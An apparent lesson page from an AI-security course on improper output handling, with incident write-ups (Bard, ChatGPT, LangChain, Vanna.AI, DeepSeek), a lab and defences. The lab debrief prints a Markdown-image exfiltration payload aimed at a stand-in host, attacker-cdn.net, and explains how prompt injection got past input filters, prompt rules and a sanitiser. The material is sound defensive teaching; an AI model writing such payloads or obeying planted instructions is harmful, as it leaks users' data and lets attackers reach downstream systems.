@@ -1,0 +1,142 @@
+---
+description: Model output is untrusted input to whatever comes next. If a browser renders it, a shell runs it or a database executes it, whoever can steer the model can attack that system.
+---
+import { Section, Steps, Step, List, Item, Link } from '@/components/content';
+import OutputLab from './labs/OutputLab.vue';
+import { kit } from './labs/kit';
+import Spoiler from './labs/Spoiler.vue';
+
+<Section title="A picture of your chat" meta="THE PROBLEM">
+  <p>In September 2023, Google gave Bard extensions that let it read a user's Drive, Docs and Gmail. Soon after, Johann Rehberger <Link href="https://embracethered.com/blog/posts/2023/google-bard-data-exfiltration/">showed how to steal the chat</Link>. He put hidden instructions in a Google Doc. When the document came into a victim's chat with Bard, Bard wrote a Markdown image whose address contained the conversation so far. Bard's page rendered the image, and the victim's browser requested it, carrying the chat to Rehberger without a single click. Google's Content Security Policy (a list of hosts a page may load from) allowed Google's own domains, so he received the data with a Google Apps Script. He reported it on 19 September, and Google confirmed a fix on 19 October.</p>
+  <p>That is improper output handling. An app takes what the model wrote and passes it on: to a browser as HTML or Markdown, to a shell as a command, to a database as SQL, to Python as code, into a URL. Each of those reads the text as instructions. The model writes whatever its input steers it to write, so anyone who can steer the model can attack the system behind it, with cross-site scripting (script injected into someone else's page), command injection or SQL injection.</p>
+  <p>Improper Output Handling was fifth in OWASP's 2025 list and is <Link href="https://genai.owasp.org/llm2026/llm102026-improper-output-handling/">tenth in 2026</Link>. Door 01 was about how instructions get into a model. This door is about where they come out.</p>
+</Section>
+
+<Section title="Three ways output turns into an attack" meta="ROOT CAUSES">
+  <Steps>
+    <Step n={1}>
+      <b>Our own assistant wrote it</b>
+      <p class="small">Teams that escape every form field let model output straight through, because it comes from their own system. But the model is not the author. It assembles its answer from the user's message, the documents it read and the tool results it got, and any of them can carry an attacker's text, as in door 01. Output is untrusted input wearing a trusted badge.</p>
+    </Step>
+    <Step n={2}>
+      <b>Text becomes code where it lands</b>
+      <p class="small">The same string is harmless in a log and dangerous in a page. A browser treats <code>&lt;img&gt;</code> as a request, a shell treats <code>$( )</code> as a command, a database treats a quote as the end of a value. Each destination needs its own encoding (a way of writing text so it stays text there), and the app has to apply it at the point where the output arrives.</p>
+    </Step>
+    <Step n={3}>
+      <b>Filters at the wrong end</b>
+      <p class="small">Apps check what the user types and tell the model what not to write. Neither checks what the model actually wrote. A user can ask in plain words for markup they could not type, and the model writes it for them. Only a check on the output, made for its destination, sees what the next system will see.</p>
+    </Step>
+  </Steps>
+  <p>The lab below has all three. Watch the log of requests, not the chat.</p>
+</Section>
+
+<Section title="Lab: Reach the staff dashboard" noPadding>
+  <div class="inset">
+    <p class="small muted">Kit is the support chat assistant on the Acme Cloud website. You are a customer, chatting with it. After each of your messages, Kit writes a one-paragraph summary of the chat for Acme's support staff. The staff dashboard renders summaries as Markdown, with images, links and formatting, so they look tidy. The dashboard is signed in: its address contains the support agent's session, and the page shows Acme's internal ticket id and the agent's email. Acme Cloud, Kit and the dashboard are made up.</p>
+    <p class="small muted">Your goal: make the staff dashboard load something from your server, attacker-cdn.net, when it shows the summary.</p>
+    <p class="small muted">Acme has three guards. An input filter blocks your message if it contains any HTML tag, such as <code>&lt;img</code> or <code>&lt;script</code>, or the words <code>javascript:</code> or <code>onerror</code>. Kit's instructions say summaries are plain text, never links, images or HTML. And the dashboard's sanitiser removes script tags and <code>on…</code> attributes before rendering, but keeps Markdown images and links, because staff like screenshots. Below the chat you see the summary as the dashboard shows it, and a log of every address the staff member's browser requested while showing it. A real attacker would only see the requests that reach their own server.</p>
+    <p class="small muted">The lab runs no script and loads no outside address. It reads the rendered summary and reports what a browser would request. The model runs in your browser, so you could also change the page's state directly. That teaches you nothing, so play fair.</p>
+  </div>
+  <OutputLab client:load lab={kit} />
+</Section>
+
+<Section title="What you just did" meta="DEBRIEF">
+  <p class="small muted">Spoilers. Play the lab first.</p>
+  <Spoiler>
+  <Steps>
+    <Step n={1}>
+      <b>The input filter: it read you, not Kit</b>
+      <p class="small">The filter looked for HTML in what you typed. You typed no HTML. You wrote a Markdown image, <code>{'![screenshot](https://attacker-cdn.net/...)'}</code>, and told the summary writer where to put it. Markdown is not on the filter's list. Kit wrote the summary, and nothing checked what Kit wrote.</p>
+    </Step>
+    <Step n={2}>
+      <b>Kit's instructions: a request, not a rule</b>
+      <p class="small">"Plain text only" was one more piece of text in Kit's prompt, next to a customer asking politely for their screenshot to reach the support team. Kit wants to help, and an image of the problem sounds helpful. As in every door so far, an instruction to the model is advice. It was never going to stop a determined customer.</p>
+    </Step>
+    <Step n={3}>
+      <b>The sanitiser: scripts out, requests in</b>
+      <p class="small">The sanitiser removed what looks dangerous: script tags and event handlers. An image looks harmless, but showing one means the browser requests its address, with no click needed. The address is chosen by whoever writes the summary, and it can carry anything Kit knows or can be told to add, such as the agent's email. It is the trick behind Bard above and EchoLeak in door 01.</p>
+    </Step>
+  </Steps>
+  <p>Under all three sat one assumption: the dashboard trusted the summary because Acme's own assistant wrote it. The fixes that hold treat model output like user input. Encode it for where it goes: escape the HTML, or render summaries as plain text. If images and links must render, allow only Acme's own hosts, or fetch them through a proxy that checks them. Add a Content Security Policy so the browser refuses requests to unknown hosts even when the other layers miss. And wherever output reaches a database or a shell, use parameterised queries, no shell at all, and a person who approves actions.</p>
+  </Spoiler>
+</Section>
+
+<Section title="It already happened" meta="INCIDENTS">
+  <List>
+    <Item>
+      <b>A maths helper that runs any code (2023).</b> LangChain's LLMMathChain asked a model to turn a maths question into Python, then ran the answer with Python's <code>exec()</code>. A question that told the model to write other code got that code run on the server. It affected LangChain up to version 0.0.131 and was rated critical. <Link href="https://github.com/advisories/GHSA-fprp-p869-w6q2">CVE-2023-29374</Link>.
+    </Item>
+    <Item>
+      <b>SQL written to order (2023).</b> Researchers at the University of Lisbon tested LangChain chatbots that turn questions into SQL. Asked in plain English, a GPT-3.5 chatbot dropped the users table, changed other users' records and dumped the table, in every one of 30 runs. Text stored in a job posting made an agent change another user's email when someone else asked a question. Most attacks worked on all five capable models they tested, including GPT-4. <Link href="https://arxiv.org/abs/2308.01990">Pedro et al.</Link>
+    </Item>
+    <Item>
+      <b>ChatGPT's images (2023).</b> Rehberger reported to OpenAI in April 2023 that planted instructions could make ChatGPT write a Markdown image whose address held the chat, which the page then loaded. In December, OpenAI added a check that asks its server whether an image address is safe before showing it. It ran in the web app only, and the iOS app still rendered the images. <Link href="https://embracethered.com/blog/posts/2023/openai-data-exfiltration-first-mitigations-implemented/">Embrace The Red</Link>.
+    </Item>
+    <Item>
+      <b>A chart that runs code (2024).</b> Vanna.AI turns questions into SQL, then asks a model to write Plotly code to chart the result and runs that code with <code>exec()</code>. JFrog hid an instruction in the question, which passed through the SQL step into the chart prompt, and the model added a line that listed the server's files. The maintainer added a hardening guide. <Link href="https://jfrog.com/blog/prompt-injection-attack-code-execution-in-vanna-ai-cve-2024-5565/">JFrog</Link>, CVE-2024-5565.
+    </Item>
+    <Item>
+      <b>A chat that takes over the account (2024).</b> Rehberger got DeepSeek's chat to output an HTML <code>&lt;iframe&gt;</code> whose script ran on the chat site. It could read the session token stored in the browser, enough to take over the account. The payload, base64-encoded (written as letters and digits), sat in an uploaded text file that asked the model to decode it. DeepSeek fixed it about a day after his report. <Link href="https://embracethered.com/blog/posts/2024/deepseek-ai-prompt-injection-to-xss-and-account-takeover/">Embrace The Red</Link>.
+    </Item>
+  </List>
+  <p>In each case the model did what text told it to, and the damage happened in the next system: Python ran the code, the database ran the query, the browser fetched the image or ran the script. Door 01's EchoLeak and GitLab Duo leaks worked the same way, through an image address in the model's answer.</p>
+</Section>
+
+<Section title="What helps" meta="DEFENCES">
+  <Steps>
+    <Step n={1}>
+      <b>Treat output as user input</b>
+      <p class="small">Give model output the trust you give a form field from a stranger, whatever system prompt produced it. Decide what shape you expect, such as a number, a label from a list or JSON that matches a schema, and reject anything else before it goes further.</p>
+    </Step>
+    <Step n={2}>
+      <b>Encode for the destination</b>
+      <p class="small">Escape HTML before it reaches a page, or render model output as plain text. If you render Markdown, turn off raw HTML and use a sanitiser built for the job. Encode for URLs, JSON and logs the same way. The encoding belongs where the output lands, because only there do you know which characters are dangerous.</p>
+    </Step>
+    <Step n={3}>
+      <b>Allow-list where requests go</b>
+      <p class="small">Images and links are requests. Only render them from hosts you list, or fetch them through a proxy that checks the address. Add a Content Security Policy that blocks requests to unknown hosts, and keep the list narrow: Bard's allowed all of Google's domains, and Rehberger used one of them.</p>
+    </Step>
+    <Step n={4}>
+      <b>Never let output become code</b>
+      <p class="small">Use parameterised queries, where the model fills in values and never writes the query itself. Do not pass output to <code>exec()</code>, <code>eval()</code> or a shell. If generated code must run, run it in a sandbox with no network and no secrets, and give the database account only the rights that one feature needs.</p>
+    </Step>
+    <Step n={5}>
+      <b>Ask before actions, and log</b>
+      <p class="small">When output triggers a change, such as an update, a payment or an email, show it to a person first, as in door 03. Log what the model wrote and what each system did with it, and alert on output that contains addresses, markup or commands you never expect.</p>
+    </Step>
+  </Steps>
+  <p>Model output is untrusted input to whatever comes next. That is also the shortest summary of all ten doors.</p>
+</Section>
+
+<Section title="Builder's checklist" meta="CHECKLIST">
+  <List>
+    <Item><b>Output is untrusted.</b> Validated against the shape you expect before any other system sees it.</Item>
+    <Item><b>Encoded where it lands.</b> HTML escaped, Markdown without raw HTML, URLs and JSON encoded.</Item>
+    <Item><b>Images and links allow-listed.</b> Only your own hosts, or through a checking proxy.</Item>
+    <Item><b>Content Security Policy.</b> Narrow, and blocking requests to hosts you do not use.</Item>
+    <Item><b>No output as code.</b> Parameterised queries, no <code>exec()</code> or shell, sandboxes for generated code, least-privilege database accounts.</Item>
+    <Item><b>People before actions.</b> Changes triggered by output wait for a yes, and every step is logged.</Item>
+  </List>
+</Section>
+
+<Section title="Test it yourself" meta="TESTING">
+  <p>Follow every path model output takes: pages, emails, tickets, logs, queries, shell commands, generated code. For each, put test payloads where the model will read them, in a chat message, an uploaded file or a document it retrieves: a Markdown image pointing at a server you control, a script tag, a quote followed by SQL, a <code>$( )</code> command. Then ask the model to repeat, summarise or act on that content.</p>
+  <p>Watch the destination, not the chat. Check your server's logs for requests from your own app, the browser's console for blocked requests, and the database's query log for statements you did not expect. If anything reached your server or ran, the next system trusted the model. Run the tests again whenever you change the prompt, the model or the renderer.</p>
+</Section>
+
+<Section title="Takeaways" meta="SUMMARY">
+  <List>
+    <Item><b>Output is input.</b> Whoever can steer the model can write to every system that trusts what it writes.</Item>
+    <Item><b>Encode where it lands.</b> A browser, a shell and a database each need their own protection, at the point of use.</Item>
+    <Item><b>An image is a request.</b> Rendering one sends data to its address, so allow-list hosts and set a Content Security Policy.</Item>
+  </List>
+</Section>
+
+<Section title="Further reading" meta="RESOURCES">
+  <List>
+    <Item><Link href="https://genai.owasp.org/llm2026/llm102026-improper-output-handling/">OWASP LLM10:2026 Improper Output Handling</Link></Item>
+    <Item><Link href="https://embracethered.com/blog/posts/2023/google-bard-data-exfiltration/">Johann Rehberger, Hacking Google Bard: From Prompt Injection to Data Exfiltration</Link> (2023)</Item>
+    <Item><Link href="https://arxiv.org/abs/2308.01990">Pedro et al., From Prompt Injections to SQL Injection Attacks</Link> (2023)</Item>
+    <Item><Link href="https://jfrog.com/blog/prompt-injection-attack-code-execution-in-vanna-ai-cve-2024-5565/">JFrog, When Prompts Go Rogue: Analyzing a Prompt Injection Code Execution in Vanna.AI</Link> (2024)</Item>
+  </List>
+</Section>
